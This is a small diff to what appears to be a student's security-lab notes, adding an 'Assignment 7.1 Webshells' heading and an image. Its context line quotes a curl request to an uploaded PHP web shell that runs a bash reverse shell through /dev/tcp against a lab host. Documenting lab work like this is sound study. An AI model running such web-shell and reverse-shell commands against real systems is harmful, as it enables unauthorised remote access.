@@ -203,3 +203,7 @@ curl "http://10.0.5.25/upload/dylwebshell.php?cmd=bash+-c+'bash+-i+>%26+/dev/tcp
 <img width="515" height="160" alt="image" src="https://github.com/user-attachments/assets/bed48f7b-c15c-4769-8a39-428a87db6221" />
 
 Once in you have complete access to the system with minimal perms but you can find some valuable information for vulnerabilities.
+
+# Assignment 7.1 Webshells
+
+<img width="514" height="473" alt="image" src="https://github.com/user-attachments/assets/5a67bbc0-cbac-4090-9294-795a9b429557" />
